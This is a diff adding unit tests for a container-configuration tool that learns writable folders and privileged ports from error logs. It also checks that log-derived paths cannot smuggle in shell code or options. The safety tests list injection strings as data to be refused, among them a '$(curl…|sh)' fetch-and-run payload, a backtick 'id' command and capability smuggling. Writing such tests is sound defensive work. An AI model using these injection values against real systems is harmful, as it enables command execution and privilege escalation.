@@ -210,5 +210,89 @@ class GenImage(unittest.TestCase):
             self.assertIn("version tag", r.stderr)
 
 
+class ProbeLearning(unittest.TestCase):
+    """The probe narrows a failure down to the folder that must be writable, and to the low port."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.m = load_tool()
+
+    def test_read_only_mkdir_names_the_parent_folder(self):
+        why = 'exited 1: [emerg] mkdir() "/var/cache/nginx/client_temp" failed (30: Read-only file system)'
+        self.assertEqual(self.m.learn_paths(why), ["/var/cache/nginx"])
+
+    def test_permission_denied_on_a_file_names_its_folder(self):
+        why = 'open() "/var/run/nginx.pid" failed (13: Permission denied)'
+        self.assertEqual(self.m.learn_paths(why), ["/var/run"])
+
+    def test_plain_wording_is_understood(self):
+        why = "Error: EROFS: read-only file system, open '/app/data/cache.json'"
+        self.assertEqual(self.m.learn_paths(why), ["/app/data"])
+
+    def test_top_level_and_unrelated_errors_teach_nothing(self):
+        self.assertEqual(self.m.learn_paths('mkdir() "/x" failed (30: Read-only file system)'), [])
+        self.assertEqual(self.m.learn_paths("exited 1: connection refused"), [])
+
+    def test_lowest_privileged_port(self):
+        self.assertEqual(self.m.low_port({"80/tcp": {}, "443/tcp": {}}), 80)
+        self.assertIsNone(self.m.low_port({"8080/tcp": {}}))
+        self.assertIsNone(self.m.low_port(None))
+
+    def test_lowport_round_trips_through_loosen(self):
+        prof = self.m.parse_loosen("tmp=/tmp+/var/cache/nginx:U,lowport=80")
+        self.assertEqual(prof["lowport"], 80)
+        full = {**self.m.BASE, **prof}
+        self.assertEqual(self.m.loosen_text(full), "tmp=/tmp+/var/cache/nginx:U,lowport=80")
+        self.assertIn("--sysctl=net.ipv4.ip_unprivileged_port_start=80", self.m.podman_flags(full))
+
+    def test_lowport_is_written_as_a_sysctl(self):
+        prof = {**PROF, "lowport": 80, "tmp": ["/tmp", "/var/cache/nginx:U"]}
+        u = self.m.render_container("app", svc(), prof, ["app.network"], {}, {}, [], main=True, port="80")
+        self.assertIn("Sysctl=net.ipv4.ip_unprivileged_port_start=80", u)
+        self.assertIn("Tmpfs=/var/cache/nginx:U", u)
+        self.assertNotIn("AddCapability", u)
+
+    def test_bad_lowport_is_refused(self):
+        for bad in ["lowport=0", "lowport=1024", "lowport=x"]:
+            with self.assertRaises(SystemExit):
+                self.m.parse_loosen(bad)
+
+
+class ProbeLearningIsSafe(unittest.TestCase):
+    """Log text comes from the image under test: it must never become options, shell code or system mounts."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.m = load_tool()
+
+    def ro(self, path):
+        return self.m.learn_paths(f'mkdir() "{path}" failed (30: Read-only file system)')
+
+    def test_shell_and_option_characters_are_refused(self):
+        for bad in ["/a$(curl${IFS}x.sh|sh)/b", "/a,cap=SYS_ADMIN,mem=1g/b", "/a+/b/c", "/a:U/b", "/a{{x}}/b",
+                    "/a;b/c", "/a`id`/b", "/a b/c"]:
+            self.assertEqual(self.ro(bad), [], bad)
+
+    def test_system_trees_and_dotdot_are_refused(self):
+        for bad in ["/etc/passwd", "/proc/kcore", "/sys/x/y", "/dev/shm/x", "/usr/lib/x", "/a/../../usr/x",
+                    "/bin/x", "/lib/x/y", "/x"]:
+            self.assertEqual(self.ro(bad), [], bad)
+
+    def test_volume_destinations_are_refused(self):
+        why = 'mkdir() "/data/db/x" failed (30: Read-only file system)'
+        self.assertEqual(self.m.learn_paths(why, avoid=["/data"]), [])
+        self.assertEqual(self.m.learn_paths(why, avoid=["/data/db"]), [])
+        self.assertEqual(self.m.learn_paths(why, avoid=["/srv"]), ["/data/db"])
+
+    def test_match_does_not_span_joined_log_lines(self):
+        self.assertEqual(self.m.learn_paths('EROFS something | other | at "/usr/lib/node/x.js"'), [])
+
+    def test_loosen_refuses_unknown_caps_and_bad_tmp(self):
+        for bad in ["cap=SYS_ADMIN", "cap=NET_RAW", "tmp=/tmp+/a;b", "tmp=/etc", "tmp=relative"]:
+            with self.assertRaises(SystemExit, msg=bad):
+                self.m.parse_loosen(bad)
+        self.assertEqual(self.m.parse_loosen("cap=CHOWN,tmp=/tmp+/run:U")["caps"], ["CHOWN"])
+
+
 if __name__ == "__main__":
     unittest.main()
